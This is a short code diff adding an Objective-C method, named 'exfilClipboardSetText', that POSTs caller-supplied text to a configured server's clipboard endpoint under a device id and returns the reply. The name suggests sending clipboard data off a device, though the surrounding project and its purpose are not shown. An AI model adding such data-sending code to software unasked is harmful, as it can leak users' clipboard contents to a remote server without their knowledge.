@@ -180,6 +180,41 @@
     }
 }
 
+- (NSInteger) exfilClipboardSetText:(NSString*)text result:(NSString**)result {
+    if (![self ensureHttpsUrlPopulated:NO]) {
+        return NSURLErrorCannotConnectToHost;
+    }
+    NSString* urlString = [NSString stringWithFormat:@"%@/actions/clipboard?uniqueid=%@&type=text", _baseHTTPSURL, _uniqueId];
+    NSMutableURLRequest* request = [NSMutableURLRequest requestWithURL:[NSURL URLWithString:urlString]];
+    request.timeoutInterval = NORMAL_TIMEOUT_SEC;
+    if (text != nil) {
+        request.HTTPMethod = @"POST";
+        request.HTTPBody = [text dataUsingEncoding:NSUTF8StringEncoding];
+        [request setValue:@"text/plain; charset=utf-8" forHTTPHeaderField:@"Content-Type"];
+    }
+
+    __block NSInteger status = 0;
+    __block NSData* body = nil;
+    dispatch_semaphore_t done = dispatch_semaphore_create(0);
+    NSURLSession* urlSession = [NSURLSession sessionWithConfiguration:[NSURLSessionConfiguration ephemeralSessionConfiguration] delegate:self delegateQueue:nil];
+    [[urlSession dataTaskWithRequest:request completionHandler:^(NSData* data, NSURLResponse* response, NSError* error) {
+        if (error != nil) {
+            status = error.code < 0 ? error.code : -1;
+        } else {
+            status = [(NSHTTPURLResponse*)response statusCode];
+            body = data;
+        }
+        dispatch_semaphore_signal(done);
+    }] resume];
+    dispatch_semaphore_wait(done, DISPATCH_TIME_FOREVER);
+    [urlSession invalidateAndCancel];
+
+    if (result != NULL && status == 200 && body != nil) {
+        *result = [[NSString alloc] initWithData:body encoding:NSUTF8StringEncoding];
+    }
+    return status;
+}
+
 - (NSURLRequest*) createRequestFromString:(NSString*) urlString timeout:(int)timeout {
     NSURL* url = [[NSURL alloc] initWithString:urlString];
     NSMutableURLRequest* request = [NSMutableURLRequest requestWithURL:url];
